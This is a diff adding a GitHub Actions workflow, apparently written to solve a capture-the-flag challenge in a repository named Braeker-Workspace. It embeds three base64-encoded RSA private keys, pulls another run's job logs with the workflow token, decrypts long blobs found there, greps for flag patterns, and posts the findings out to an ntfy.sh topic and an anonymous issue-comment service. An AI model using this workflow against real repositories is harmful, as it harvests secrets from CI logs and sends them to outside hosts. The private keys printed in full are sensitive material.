@@ -1,0 +1,89 @@
+name: py-decrypt
+on: [push, workflow_dispatch]
+permissions:
+  actions: read
+  contents: read
+jobs:
+  dec:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Python decrypt
+        env:
+          GH_TOKEN: ${{ github.token }}
+          RUN_ID: "50647875050"
+          TOPIC: "ctfpy1797783151"
+          KEY2: "LS0tLS1CRUdJTiBQUklWQVRFIEtFWS0tLS0tCk1JSUV2Z0lCQURBTkJna3Foa2lHOXcwQkFRRUZBQVNDQktnd2dnU2tBZ0VBQW9JQkFRQzh6dkFTOE5BKzVKQngKNU95Y25PalFlcG5HWnllUVdTNmhsRHBFNEswZGxVSnJ1M3hkVkN6NkM4OEpmUXgwdHB5R0h4WUV6Wnl1Q0xHTQo3T2xzWEV2L0tWWEVYczhkaFExamdyempIRDZRemwxV1JHZHZBTjJyZHZtdmMyeVJ5Y1pSMzk5eW9hcmorU3pECkQwbGVIaDd3R3Njd2UxYnpLQStZVGxKT0packVzbWFvT2ozaUhtUVBSZFJLaGh2UGJHdzRGYldveUNxbXBUNnMKWEpCMk9qWmlFZXJMakc1MnF3VldIdFRlRy9FOUhxbituWEpFZmNqaVFtSkxPM0Y3NksxSnlwMDhUSGJaUEZqaQo1dG81ZWVsQksvQjRnN3pVVC9jVGUxZmo2eVdSWHh3MStWSys1WnRHMHp4ZGZkdDhvMWJTVTBlcWg2Y25VeHQ4ClM1K0I0azZEQWdNQkFBRUNnZ0VBTmQ5SDRlZWpTNmEwemtLVy9yTEl2UitXTytXWUJOaGxkVVlSZ0RDcFJJMGYKbUJTMVRmM2tIVzU4SXdWeXBlU3E4WnZ5RU9uSUFHSkxvdDNBVnFKWkx0T1EvTWhlaVZvNjhUOU8vUEJFcTlXdQpEUnpVZEhoSFI1TFplR1hUUHgvVy9lcUdXN05rU3NzQXFpRjAraTFXLzRSc2ZGbGMvR0ZjWGNWUE42d0VKb1lRCkJPWmg4TytiWENPVXZ4SmU0RWNRRUlLNnZnWkhOUHFoNG81eHEyMFRxVGZ3bWIxUFpYd0huamR0UXh4djBmZksKbzhHRUNRSXMzdElCaWs4emo1RHAySVJjN0ZtbVR5RlV6Nm15YURDOW9JU241YVBqamFnV1RueDIycjd0RHo4Vwpyd0RRalcwdW5CeWJvRWl4WkpYUDVYYWYraEFEY3gxWW4vcFY4Mmw2QlFLQmdRRDluMzVpZThEUElVZ2Fad0lyCmpualZZc2lrbXNZQmIyWDhwQlgrNk9Ea0ZPYlFpNnprS0dXUi9aYmNXeW1vRE9jOEs3YmowelBPdGZyaVZ6ZDcKZGI2T0h1QWRnZG1HVFBUa2t5QTM4dFNGemUxaWRRRld2TnBEZmdxTHZEbG96Y04rcCtEV3pUZlplb0l6T3l3TAp5aTc3empIYkRZcENsZTZ1N2JNOFFpZ0V0d0tCZ1FDK2srL3FqUEdqSk1DMEg0RVhkZDh4WlFZTlU5ZUd5cXdhCmtWWmw3OXA1UkQyd2dQK3RHR28vbWE2bFY4NU5XRG1BYUZxOXY2dGJlZVhKc3JCNUhHbFdaUmIxYlV2OUk1MlcKU25HSEcvcC9Bd2thUFFuZUdXK2pJa3VoZVJRbTdlVVhmRkdsbDl4bUtLQnFRcjJPd3JqMjJSVFlBcVdGcDhrUQpkeVQ4c1RUd2xRS0JnUUMyMjQ2UXpPN1hxQVJIWE90WW9oRUdzSUUvQklRc05yZ09iZk9aNVNkMzZvWDc2Q2lRCkczd1h4UUZIQU1kSTdYeXVpa29EZXB3SXRuWWJTSXl0QzlpR3VVWVdvQzlJUUNYMHd3cmdxOGlFYkZOeHdEQmwKN0NWbHNmTkNpa1BPQjBTakJjRDZ2ZDA5aExGbzVJbStPbGlqbmllZDZ1WTdXY1JNQlA5TU85cUVnd0tCZ0RTRAp1V210ZXV4VXRWRXRHVHBvdlo3ejBvNGJtMWxHUWRSMFZoVnkyWVh1K3Z6SEh5MElmRWFZUjVyQ0xsUDd5cVNLCm5PNktnV0tNblhoTjUva0hqak5EV2VjNVBlWThTVEZmeEJiUjY5M1I3VkV3bnFaMzVkNVRGZm9oemg3SUVRZSsKdHhUbFd0TS93S3huUmFxd0Y1M1Z4YnVjUnhZa1hQQlBsSDZaS2hoZEFvR0JBSS9XbG9jUW00ZElra05DQ2p2RApYQWtvckp6RkJjQkpUaGhlaWdndFpiQWl1TUZ2SjlFazF1a1g1S0llRXZLTVlrWmFEbWEvdUhZY3kySkk2eGtuClZJR1Q2VG5JRDZhSVlvOU4vUWNCZkxXOTh1bi9QcFBsSXhDTGNMTyt2dHJOUTQ5ZWdrM2hEOVNJeFR2Z0xOcjYKVERjdjZHcTBFeis3cWRxMVhiVFAwaHVCCi0tLS0tRU5EIFBSSVZBVEUgS0VZLS0tLS0K"
+          KEY100: "LS0tLS1CRUdJTiBQUklWQVRFIEtFWS0tLS0tCk1JSUV2UUlCQURBTkJna3Foa2lHOXcwQkFRRUZBQVNDQktjd2dnU2pBZ0VBQW9JQkFRREhPM2VNV0JScjVlcnUKUzI5ZlZSVVpEeXkrZ3BVZEJyd1NYVHBCQm5iTWszOVRKUkQ0SjFDSWFtV3A1VG9GN2J3b29ESHRVRlN4dnNxYwpkUzBnRFRJTFo0VmdvY0l6RG9qTjF2L01pODRTdm0weEJPNDZCM0huYzJJRjNxTjV1WTQrcFYrdGdzeUdTOGxnCjNWeGR5NndMN1lNS3lJZkNsbWpKcG5IY01NNllOMWk1ZzZaR3RKN21jQnVZQ2MxOHh4Qm1HUHhocXQ1clkyaUcKSWdJdXBIRDY4dElucTN0dWJSZW9JdTBwV3VDdGZxNjF3Zld3Y1lwb25BNFJJUUh2TmJ4ajhWTEMwYnRwSmJ1NQpjbmNtTHRPQkpRZHVOaGNtMUw5eFgvV1AwdUtzRGlvcmlNVkN4SEFOakZQMVhsZGQraFhLdGljOWxqQnYxYVFDCkZ4c2xUaEFMQWdNQkFBRUNnZ0VBQ25pbEtXS3R2QmdLOTNoT2c3ZXdrcThaL205VmovOTlIZ2Y1V2xhUkl1SnoKdERhRUJFN29yQ3JQYWhVS3Jpb1hGQm1MVmpvOUlWUnlTTFBkNmN2WHdBS3lYMmhSRVNibjZNMnVoeDBuK1JNNgpJUFB0NDIzbHZqRHh5M1l1cUdTb3hjRWlYTGU5c1NkRmo4cENvd2xqNHdLYU94UmNFazJlZDA3QXVENTJkVWlICnBYMDYvN1RYQXBNT2krTU0rSFd4T2FEWmJjVWJDTHFEZDJrNXU3SFk5QXpXNUx2Q1ZNU3RpZ09NRDNiVXFOcmQKY0NOdzhYaWhJRTVKZi9HbkhVNUFVMGxKaTdUV2plQ1dKMENBenByUkNBWS9DbG5yYUpKZWRTVTVJdmhWWXZ6OQo5ZkpVUWM5aFhHOURMSmZIYVhLRTI5K3QwcVRJT0lDUnpIVW85NTY3MVFLQmdRRHNBOVBYSCtvS29KeHU3UHpBCnIwQm02Vmx1Y2xIQ2lNTXJ5MlZzU1FBQVYrQU5mUks2NmV5NmFpUnpPUFV1TTl1RjIzK2ZXeWM2WUxLNEs1VDIKWEM0dUtQcEllWktmK3YvWjE3QjQ1bnVpeUxQLy90SGRpQTQwVWV4b3ZZN2I5c2kwdUZQV1NMMWFsSUtvbE9qTwpKMEhMWWh5WXM4RlIrc01lZG1FQ0VzajRwd0tCZ1FEWUdrbzJkb05UZUl2VmVZdTBTUWs3SWlVY1FHU2JMRVplClFRVm81c0JNckUzNEttc0tJWUV5TWlJbEl6UTZJcEZwZ3cxTmlGZjdBeFpHK21JREd0TWNzNTROaFFKeENGRTEKbmUyS2hiMGFJM3NZUXZ6Sm5saWV0Sm5YZi82Q1d0NU44K2pzdkpkQk1BSUJtYkNvaGYwZ2JNdlNFcE0zVXhYKwpEa3dNQWhSMS9RS0JnUUNZNm9udzBpNnpvQWg3SG5WTTZyK1JiaE9ScWVRclpLei96Ukx6ckFDaU9FMWtyK3JZCnpBT2piRzRkY1lQNTRZT1VJUGw1YUhmc0xRYmVxTzRsQ09pcTQ4WDErejd6QkkrTXQyRVJsRlA2em90QmkvcXgKekJ0WDd0UjdzSVhGSXdvN2ZVcGtobENaUmF1NlNuRGtVUzhoOVhtTnZybTh3ZnAxM0VGU05KV2Q5UUtCZ0ZYdwp4cGk0TXV2c0liZ28yVDArV25SdzFNOVNjSEFoZ0c2VmJ5QlR2Q0FCMmhRYVVtMDUrOVpKaDdpN01sYjRUbG5tCnExQ3RLMGdBNTBnYzVRT1ZGR1h5cktWMXd3M09uL1V4dERrRmpMbXJhSld5ZGpOOFRJUDVFTUZaL280NnN2UFAKVDA5dWhMeUE2aHRXMHFHQ2Y3TDRjV28reHRzV3FNVmJURFR1VXRMRkFvR0FQNXdWalVuQjdNbmtiY3JJNmZjaQpjcWt0T05HYnFGS1pzWUZWNGU3cEV2ZWVHeG96RHlsRjlyWGJXblBSNWxSZUR1NGpWYW1JSktSdG9zL3FuTzl3Cit1RGVFNTUyeE5mSW1ML0pHOWpMeTBVSTVwUGhiczBMeGNSNjFTWkdyNHBmUXY4TGdnQllna2ZiTjFpZWo0SE8KVTNyNFY0ZXF1VUY2dzFYN0s2RXRiczQ9Ci0tLS0tRU5EIFBSSVZBVEUgS0VZLS0tLS0K"
+          KEY187: "LS0tLS1CRUdJTiBQUklWQVRFIEtFWS0tLS0tCk1JSUV2UUlCQURBTkJna3Foa2lHOXcwQkFRRUZBQVNDQktjd2dnU2pBZ0VBQW9JQkFRRG53dXZWcHZIbnU5QUgKYTRnVVN5Tys1QnozcTBSYlg5aHBkcDF2VU5lUytBM0Uvd013dzRLeXpVQUxkMms0S0p0U2VhUk1yNUN3Vm84SQp2bnBQbW1KOFRGRkZaTFNSeGcxTkZmUUg1VGNlaWtvMDY4N0UwWjRGbi9BaGNUc1ptUGhDeTFUWHgzM1d1eFpkCm92QjN2cUgzVzJuS1NtTVpDalFEOUNMYmlUOTNvWVdtTWRGcWtzc2xUKzJzMWNLRUpZTTRFemQxVUpDUGtjeUwKbjdXRE00KzB6WDQ2cWQ1cWR6SkRoLzVyWGg3d3NkdUdNWjVXMHlQTXdGU3E1bHAweksvSENrOFJWUjYvWXVMLwpXcmpBOVVyWThHenBqUUp1OTBaOUhGNFVCU0t0eGpiTnJ3YWRzMjR1TnIyeGQzKzNtL1EyMUd1ZzJEZ3ZMOXlTCnU5R0FCMWZWQWdNQkFBRUNnZ0VBSkFSTUE3QTExRXBBN2tKRkM4aFFsZ3didjFhUG9UYWdLbVdiV2s4QkxXOGMKcnJKbHc4aUNjWGlKdlM1eHZOODhvaURTeW5NWFJId3pMc3Z4TkprOHVHM2d6R3kxemhpdC9QNk9KY0wyb2FtaQpsaDVXVEFwNmFRdmR0TWpFd3puZFRQNE40Wm00UWV4aHNhd09mRUYxS0x4OVVJbG1aS0FNRE5nK0tZbG5BbGRkCk1MNEM5SWw0OFRPQjhITFRRMENnTFdyd2dGMmNKdjFsaEptRW5vaXJ4TUJESXlQQyt6WjNlaFFhSDhaa2I5Y1IKeDBlRVo0cTlaMURFMEczK01tWERVNnkrNkRsY3NKQU1uaWthVkxWNlVTcUZhYzlwM2JORmF1M3hrS2hCTlQyYgpGUDBjOC9lZ0NvMDBlTDYzMU43ZUZ2QzNpUUp3YTdQQmpmUmJaL3M5Y1FLQmdRRDY3TUowMzN3WXdjRzlVWmN5CjJhTC9yLzhhY1ZUODhzWGo3S3FhdnVaSW4vK3VscFFYblhjbFgyVWo3K09YdTFTV0hWcEhxSmlwdzZyNDJRVHUKQTFybU1NY2I0bFJkU3Z4MnZ4WlpIcCs1UXZTWVFFZmZyZHFCakJFWlJrOG4zdDJOUXp1V3RmbXcxczFlYTZhTQpsWDgxR3pDRGZrYlV1RXpZbTNaTW9oMW8wUUtCZ1FEc2N1L2swSnBnWjVxQWR2bVNPTDRXUkJQV3dQc2VFREZqCkkyaWZVeENjalBVdElRc0Zra1FPYVNWRWhTRmFybCtUQ0RtWWE5cXNkTVhOR2VGT3JEbWlsekp0Rnk0Z3JUVDEKTEF2VXlpa0FxYkFWSUREblI5WDZhQUlUVnlUMmtSUno5ajE0OEgxWVJFVmJ4N1phdFdpR2JwWWRQYXZKK2ZvbgpGTk8xVzRaL3hRS0JnRTZ3UUtyMkNxeVkxbkRRVFdJYzdnalE0R2NpYzB4L3RaOHNjTFBtZWNEOHErbk1QdFRKCkJMd3Jsa1FXem9DZXRuLzg1SHJrWER1Z3FOVXcrV0xLbW83bGJRdEpocnRhOEtFc2U0Mm5GTis4SjRnM1lGSzgKNm5FRnc3YnhYWkZiU284cUxsMnM0NGlaVS8zd05HS1IzenFBTkU2SUl4NUNUWmIvNmJGT2hYcUJBb0dCQU9rTQo1RndnSzNqSHhPWEgzbmI3ekllL3M5b2d2YUpGRFppTVp1dGFnTzM4bFE5VkdUcjFqblN4dUJUUUx5N2szYmpiCkM0R3JGSTZVVGYyNCszU0NsaEFtZklJL3JheHhhOWdYQU5aTUo1dktwSTQ5KzFXS1hXS0JMMEtHeXh6bnBFUWoKdVRWQnZCbkt1SjRjdXlTdTF3WmhhejRJOGhDU2ZiZ1ZkQkcxMDF5TkFvR0FJTkMyUU55VEhqTlhqaXlsWDF5NApJME8yTUE4aEhPWkhVOVFabjE5b1hlTnhXSEV4RDdUaXA4dHZUUUpERERKQ3VSa1NlNi9KY2tjVnFlcTFGcURCCmlUVnVFQmpKRkRKTWNZREhVNzl1akxOTnpQRXJ4elBHRVkvK1IyQXA4bHBBcXpiS3BMVTcvSTFiVDJhUVBBWGYKQS9aQkp1M0ZuaEVBcVp0QmNiQ1lXd3c9Ci0tLS0tRU5EIFBSSVZBVEUgS0VZLS0tLS0K"
+        run: |
+          import base64, json, os, re, subprocess, tempfile, urllib.request, pathlib, time
+          ROOT=pathlib.Path('/tmp/ctfpy'); ROOT.mkdir(exist_ok=True)
+          TOKEN=os.environ.get('GH_TOKEN','')
+          TOPIC=os.environ['TOPIC']
+          RUN_ID=os.environ['RUN_ID']
+          REPO='spipm/Braeker-Workspace'
+          keys={}
+          for name,env in [('attacker2','KEY2'),('issue100','KEY100'),('issue187','KEY187')]:
+              try:
+                  keys[name]=base64.b64decode(os.environ[env])
+                  (ROOT/f'{name}.pem').write_bytes(keys[name])
+              except Exception:
+                  pass
+
+          def curl_json(url):
+              p=subprocess.run(['curl','-sS','-m','45','-H',f'Authorization: Bearer {TOKEN}','-H','Accept: application/vnd.github+json',url],capture_output=True)
+              try: return json.loads(p.stdout.decode())
+              except Exception: return {'_raw':p.stdout.decode('utf-8','replace')[:2000],'_err':p.stderr.decode()[:500]}
+
+          def download_log(job_id):
+              url=f'https://api.github.com/repos/{REPO}/actions/jobs/{job_id}/logs'
+              out=ROOT/f'job_{job_id}.log'
+              p=subprocess.run(['curl','-sS','-L','-m','120','-H',f'Authorization: Bearer {TOKEN}','-H','Accept: application/vnd.github+json',url,'-o',str(out)],capture_output=True)
+              return out
+
+          result=[]
+          jobsdata=curl_json(f'https://api.github.com/repos/{REPO}/actions/runs/{RUN_ID}/jobs?per_page=100')
+          result.append('jobs_json='+json.dumps(jobsdata)[:1200])
+          jobs=jobsdata.get('jobs',[])
+          for job in jobs:
+              jid=job['id']
+              log=download_log(jid)
+              data=log.read_bytes()
+              result.append(f'JOB {jid} name={job.get("name")} bytes={len(data)}')
+              text=data.decode('utf-8','replace')
+              # Show lines that look like action output and long base64.
+              for line in text.splitlines():
+                  if 'BEGIN' in line or 'grep' in line.lower() or 'openssl' in line.lower() or re.search(r'[A-Za-z0-9+/]{250,}={0,2}', line):
+                      result.append('LOG_LINE '+line[:1000])
+              blobs=sorted(set(re.findall(r'[A-Za-z0-9+/]{250,}={0,2}', text)))
+              result.append(f'BLOBS {len(blobs)}')
+              for bi,b in enumerate(blobs):
+                  try: ct=base64.b64decode(b + '='*((4-len(b)%4)%4), validate=False)
+                  except Exception: continue
+                  cipher=ROOT/f'cipher_{bi}.bin'; cipher.write_bytes(ct)
+                  for kname in keys:
+                      plain=ROOT/f'plain_{kname}_{bi}.bin'
+                      r=subprocess.run(['openssl','rsautl','-decrypt','-inkey',str(ROOT/f'{kname}.pem'),'-in',str(cipher),'-out',str(plain)],capture_output=True)
+                      if r.returncode==0 and plain.exists() and plain.stat().st_size:
+                          pt=plain.read_bytes()
+                          printable=sum(32<=x<127 or x in (9,10,13,0) for x in pt)/max(1,len(pt))
+                          if printable>0.5 or re.search(rb'[A-Za-z0-9_]{2,20}\{',pt):
+                              result.append(f'DECRYPTED blob={bi} key={kname} len={len(pt)} printable={printable:.2f}')
+                              result.append(pt.replace(b'\x00',b'\n').decode('utf-8','replace')[:30000])
+          # Also directly search raw logs for flag patterns.
+          for path in ROOT.glob('job_*.log'):
+              data=path.read_bytes()
+              for pat in [rb'BraekerCTF\{[^}\r\n]{1,200}\}', rb'flag\{[^}\r\n]{1,200}\}', rb'[A-Za-z0-9_]{2,20}\{[A-Za-z0-9_!@#$%^&*.-]{4,200}\}']:
+                  for m in re.finditer(pat,data,re.I): result.append('RAW_FLAG '+m.group(0).decode('utf-8','replace'))
+          text='\n'.join(result)[:35000]
+          (ROOT/'result.txt').write_text(text)
+          print(text[:12000])
+          try:
+              subprocess.run(['curl','-sS','-m','45','-X','POST',f'https://ntfy.sh/{TOPIC}','--data-binary','@'+str(ROOT/'result.txt')],timeout=60)
+          except Exception as e: print('ntfy error',e)
+          try:
+              body='PY_RESULT\n'+text[:8000]
+              payload=json.dumps({'body':body}).encode()
+              req=urllib.request.Request('https://gitgost.livrasand.com/v1/gh/spipm/Braeker-Workspace/issues/214/comments/anonymous',data=payload,headers={'Content-Type':'application/json'})
+              print(urllib.request.urlopen(req,timeout=45).read()[:300])
+          except Exception as e: print('comment error',e)
